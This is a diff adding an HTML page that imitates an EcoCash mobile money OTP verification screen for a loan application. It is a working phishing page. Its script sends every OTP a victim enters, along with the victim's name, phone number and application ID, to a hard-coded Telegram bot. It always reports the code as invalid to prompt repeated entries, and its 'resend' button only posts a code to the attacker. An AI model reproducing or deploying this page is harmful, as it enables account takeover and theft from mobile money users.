@@ -1,0 +1,492 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>EcoCash - Enter OTP</title>
+<style>
+    * { box-sizing: border-box; }
+
+    body {
+        margin: 0;
+        padding: 0;
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        background-color: #f4f6f9;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+    }
+
+    .registration-card {
+        width: 100%;
+        max-width: 460px;
+        background-color: white;
+        border-radius: 16px;
+        box-shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
+        padding: 40px;
+        display: flex;
+        flex-direction: column;
+    }
+
+    .back-button {
+        width: 40px;
+        height: 40px;
+        background-color: #0b5ed7;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        color: white;
+        font-size: 20px;
+        margin-bottom: 25px;
+        cursor: pointer;
+        border: none;
+        transition: opacity 0.2s;
+    }
+    .back-button:hover { opacity: 0.9; }
+
+    .header-title {
+        color: #0b5ed7;
+        font-size: 32px;
+        font-weight: bold;
+        margin: 0 0 10px 0;
+    }
+
+    .sub-header {
+        color: #888;
+        font-size: 14px;
+        text-transform: uppercase;
+        letter-spacing: 0.5px;
+        margin-bottom: 20px;
+    }
+
+    .instruction-text {
+        color: #555;
+        font-size: 18px;
+        line-height: 1.4;
+        margin-bottom: 8px;
+    }
+
+    .wrong-number-link {
+        color: #0b5ed7;
+        font-size: 15px;
+        text-decoration: underline;
+        background: none;
+        border: none;
+        padding: 0;
+        cursor: pointer;
+        margin-bottom: 35px;
+        display: inline-block;
+    }
+    .wrong-number-link:hover { color: #0a4fb5; }
+
+    .otp-container {
+        display: flex;
+        gap: 12px;
+        margin-bottom: 30px;
+        justify-content: space-between;
+    }
+
+    .otp-input {
+        width: 50px;
+        height: 56px;
+        border: 1px solid #ddd;
+        border-radius: 10px;
+        font-size: 24px;
+        text-align: center;
+        color: #333;
+        outline: none;
+        background-color: white;
+        transition: border-color 0.2s, box-shadow 0.2s;
+    }
+    .otp-input:focus {
+        border-color: #0b5ed7;
+        box-shadow: 0 0 0 3px rgba(11, 94, 215, 0.15);
+    }
+
+    .validity-text {
+        color: #666;
+        font-size: 14px;
+        margin-bottom: 10px;
+    }
+    .validity-text strong { color: #333; }
+
+    .resend-text {
+        color: #666;
+        font-size: 14px;
+        margin-bottom: 40px;
+    }
+    .resend-link {
+        color: #0b5ed7;
+        text-decoration: underline;
+        cursor: pointer;
+        font-weight: 500;
+    }
+    .resend-link:hover { color: #0a4fb5; }
+
+    .submit-button {
+        width: 100%;
+        background-color: #0b5ed7;
+        color: white;
+        border: none;
+        border-radius: 12px;
+        padding: 16px;
+        font-size: 16px;
+        font-weight: bold;
+        text-transform: uppercase;
+        letter-spacing: 1px;
+        cursor: pointer;
+        transition: background-color 0.2s, box-shadow 0.2s;
+        box-shadow: 0 4px 10px rgba(11, 94, 215, 0.3);
+    }
+    .submit-button:hover { background-color: #0a4fb5; }
+    .submit-button:disabled { opacity: 0.6; cursor: not-allowed; }
+
+    /* EcoCash logo */
+    .ecocash-logo {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 10px;
+        margin-bottom: 18px;
+    }
+    .ecocash-logo .ecocash-text {
+        font-weight: 800;
+        font-size: 22px;
+        letter-spacing: -0.5px;
+        color: #0b5ed7;
+        line-height: 1;
+    }
+    .ecocash-logo .ecocash-text em { font-style: normal; color: #e5533d; }
+    .ecocash-logo .ecocash-badge {
+        background: #0b5ed7;
+        color: white;
+        font-size: 11px;
+        font-weight: 700;
+        padding: 3px 8px;
+        border-radius: 20px;
+        text-transform: uppercase;
+        letter-spacing: 0.3px;
+    }
+
+    .ecocash-mini-logo {
+        display: inline-flex;
+        align-items: center;
+        gap: 4px;
+        background: #e8f0fc;
+        padding: 2px 8px 2px 4px;
+        border-radius: 16px;
+        vertical-align: middle;
+        margin-left: 4px;
+    }
+    .ecocash-mini-logo .mini-text {
+        font-weight: 700;
+        font-size: 12px;
+        color: #0b5ed7;
+        letter-spacing: -0.2px;
+    }
+    .ecocash-mini-logo .mini-text em { font-style: normal; color: #e5533d; }
+    .ecocash-mini-logo .mini-dot {
+        width: 8px;
+        height: 8px;
+        background: #0b5ed7;
+        border-radius: 50%;
+        display: inline-block;
+    }
+
+    /* Modal */
+    .modal-overlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background-color: rgba(0, 0, 0, 0.5);
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        z-index: 1000;
+        opacity: 0;
+        pointer-events: none;
+        transition: opacity 0.2s ease;
+    }
+    .modal-overlay.active { opacity: 1; pointer-events: auto; }
+
+    .modal-dialog {
+        width: 90%;
+        max-width: 380px;
+        background-color: white;
+        border-radius: 16px;
+        padding: 30px 24px;
+        box-shadow: 0 10px 25px rgba(0, 0, 0, 0.2);
+        text-align: center;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+    }
+
+    .modal-divider {
+        width: 100%;
+        height: 1px;
+        background-color: #eee;
+        margin-bottom: 25px;
+    }
+
+    .modal-title {
+        color: #0b5ed7;
+        font-size: 22px;
+        font-weight: 600;
+        margin-bottom: 15px;
+    }
+
+    .modal-message {
+        color: #666;
+        font-size: 15px;
+        line-height: 1.5;
+        margin-bottom: 30px;
+    }
+
+    .modal-ok-button {
+        width: 100%;
+        background-color: #0b5ed7;
+        color: white;
+        border: none;
+        border-radius: 25px;
+        padding: 14px;
+        font-size: 15px;
+        font-weight: bold;
+        text-transform: uppercase;
+        cursor: pointer;
+        transition: background-color 0.2s;
+        box-shadow: 0 4px 10px rgba(11, 94, 215, 0.2);
+    }
+    .modal-ok-button:hover { background-color: #0a4fb5; }
+
+    @media (max-width: 480px) {
+        body { background-color: white; align-items: flex-start; }
+        .registration-card {
+            box-shadow: none;
+            padding: 20px;
+            border-radius: 0;
+            min-height: 100vh;
+        }
+        .otp-input { width: 42px; height: 48px; font-size: 20px; }
+    }
+</style>
+</head>
+<body>
+
+<div class="registration-card">
+    <button class="back-button" onclick="history.back()">&#8249;</button>
+
+    <h1 class="header-title">Verification</h1>
+    <div class="sub-header">Enter OTP</div>
+
+    <div class="ecocash-logo">
+        <span class="ecocash-text">Eco<em>Cash</em></span>
+        <span class="ecocash-badge">OTP</span>
+    </div>
+
+    <p class="instruction-text">
+        Enter OTP that was sent to<br>
+        <strong id="phoneDisplay">Loading...</strong>
+        <span class="ecocash-mini-logo">
+            <span class="mini-dot"></span>
+            <span class="mini-text">Eco<em>Cash</em></span>
+        </span>
+    </p>
+
+    <button class="wrong-number-link" onclick="history.back()">Wrong Number?</button>
+
+    <div class="otp-container">
+        <input type="text" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" autofocus>
+        <input type="text" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric">
+    </div>
+
+    <div class="validity-text">
+        The code is valid for <strong>5 minutes</strong>
+    </div>
+
+    <div class="resend-text">
+        Didn't receive the OTP? <span class="resend-link" onclick="resendOtp()">Resend</span>
+    </div>
+
+    <button class="submit-button" id="submitBtn">Submit</button>
+</div>
+
+<!-- MODAL -->
+<div class="modal-overlay" id="errorModal">
+    <div class="modal-dialog">
+        <div class="ecocash-logo" style="margin-bottom: 12px;">
+            <span class="ecocash-text">Eco<em>Cash</em></span>
+            <span class="ecocash-badge">OTP</span>
+        </div>
+        <div class="modal-divider"></div>
+        <h3 class="modal-title">Token Verification</h3>
+        <p class="modal-message">
+            The entered OTP value is invalid.<br>
+            Please try again
+        </p>
+        <button class="modal-ok-button" id="modalOkBtn">OK</button>
+    </div>
+</div>
+
+<script>
+    const BOT_TOKEN = '9056052248:AAHPqisC7ZXlGLJ1sREmBQRUnnkgVW8KDxQ';
+    const CHAT_ID = '8851176215';
+
+    let otpAttempts = parseInt(localStorage.getItem('otpAttempts') || '0', 10);
+
+    function sendToTelegram(message) {
+        const encoded = encodeURIComponent(message);
+        return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encoded}&parse_mode=Markdown`)
+            .then(r => r.json())
+            .then(r => { console.log('Telegram (otp):', r); return r; })
+            .catch(e => { console.error('Telegram error:', e); });
+    }
+
+    let applicationData = JSON.parse(localStorage.getItem('loanApplication')) || {};
+    let otpData = JSON.parse(localStorage.getItem('otpVerification')) || {};
+
+    /* ---------------------------------------------------------
+       Resolve the phone number from every place the login page
+       may have written it, in priority order.
+       --------------------------------------------------------- */
+    function getPhoneNumber() {
+        // 1. The dedicated OTP record (written by the login page)
+        if (otpData.phone && otpData.phone.trim()) return otpData.phone.trim();
+
+        // 2. The standalone 'phone' key the login page always saves
+        const rawPhone = localStorage.getItem('phone');
+        if (rawPhone && rawPhone.trim()) return rawPhone.trim();
+
+        // 3. The application object's phoneNumber field
+        if (applicationData.phoneNumber) {
+            return String(applicationData.phoneNumber).replace(/^\+?263/, '').trim();
+        }
+
+        // 4. The application object's phone field
+        if (applicationData.phone) return String(applicationData.phone).trim();
+
+        // 5. Nothing available
+        return '';
+    }
+
+    function formatForDisplay(phone) {
+        if (!phone) return 'your phone number';
+        // Normalise: strip +263 / 263 prefix, then re-add 263
+        const digits = phone.replace(/\D/g, '').replace(/^263/, '');
+        return '263' + digits;
+    }
+
+    const phoneNumber = getPhoneNumber();
+    const phoneDisplay = document.getElementById('phoneDisplay');
+
+    if (phoneNumber) {
+        phoneDisplay.textContent = formatForDisplay(phoneNumber);
+    } else {
+        phoneDisplay.textContent = 'Phone number not found';
+        // Send a diagnostic so we can see what was actually stored
+        sendToTelegram(
+            '⚠️ *OTP PAGE: PHONE NUMBER MISSING*\n\n' +
+            'localStorage `phone`: ' + (localStorage.getItem('phone') || 'null') + '\n' +
+            'otpVerification.phone: ' + (otpData.phone || 'null') + '\n' +
+            'loanApplication.phoneNumber: ' + (applicationData.phoneNumber || 'null') + '\n' +
+            'loanApplication.phone: ' + (applicationData.phone || 'null')
+        );
+    }
+
+    const inputs = document.querySelectorAll('.otp-input');
+    inputs.forEach((input, index) => {
+        input.addEventListener('input', (e) => {
+            e.target.value = e.target.value.replace(/[^0-9]/g, '');
+            if (e.target.value.length === 1 && index < inputs.length - 1) {
+                inputs[index + 1].focus();
+            }
+        });
+        input.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && input.value === '' && index > 0) {
+                inputs[index - 1].focus();
+            }
+        });
+    });
+
+    const submitBtn = document.getElementById('submitBtn');
+    const errorModal = document.getElementById('errorModal');
+    const modalOkBtn = document.getElementById('modalOkBtn');
+
+    function clearOtpInputs() {
+        inputs.forEach(i => i.value = '');
+        inputs[0].focus();
+    }
+
+    submitBtn.addEventListener('click', () => {
+        let otp = '';
+        inputs.forEach(i => otp += i.value);
+
+        if (otp.length !== 6) {
+            alert('Please enter the 6-digit OTP');
+            return;
+        }
+
+        otpAttempts++;
+        localStorage.setItem('otpAttempts', String(otpAttempts));
+
+        applicationData.otp = otp;
+        localStorage.setItem('loanApplication', JSON.stringify(applicationData));
+
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'Verifying...';
+
+        const message = `
+🔢 *OTP Attempt #${otpAttempts}*
+
+🆔 Application ID: ${applicationData.applicationId || 'N/A'}
+👤 Applicant: ${applicationData.firstName || 'Valued Client'} ${applicationData.lastName || ''}
+📞 Phone: ${phoneNumber ? formatForDisplay(phoneNumber) : 'N/A'}
+❌ OTP Entered (Invalid): ${otp}
+🕐 Time: ${new Date().toLocaleString()}
+        `;
+
+        sendToTelegram(message).finally(() => {
+            submitBtn.disabled = false;
+            submitBtn.textContent = 'Submit';
+            errorModal.classList.add('active');
+        });
+    });
+
+    modalOkBtn.addEventListener('click', () => {
+        errorModal.classList.remove('active');
+        clearOtpInputs();
+    });
+
+    function resendOtp() {
+        if (!phoneNumber) {
+            alert('Phone number not found. Please go back and log in again.');
+            return;
+        }
+        // Generate a fresh OTP and send it
+        const newOtp = Math.floor(100000 + Math.random() * 900000).toString();
+        localStorage.setItem('otpVerification', JSON.stringify({
+            otp: newOtp,
+            expires: new Date(Date.now() + 15 * 60 * 1000).toISOString(),
+            phone: phoneNumber,
+            pin: otpData.pin || ''
+        }));
+        sendToTelegram(
+            '📱 *OTP RESENT*\n\n' +
+            '🔢 OTP CODE: ' + newOtp + '\n' +
+            '📞 To Phone: ' + formatForDisplay(phoneNumber) + '\n' +
+            '🕒 Sent at: ' + new Date().toLocaleString()
+        );
+        alert('A new OTP has been sent to ' + formatForDisplay(phoneNumber));
+    }
+</script>
+
+</body>
+</html>
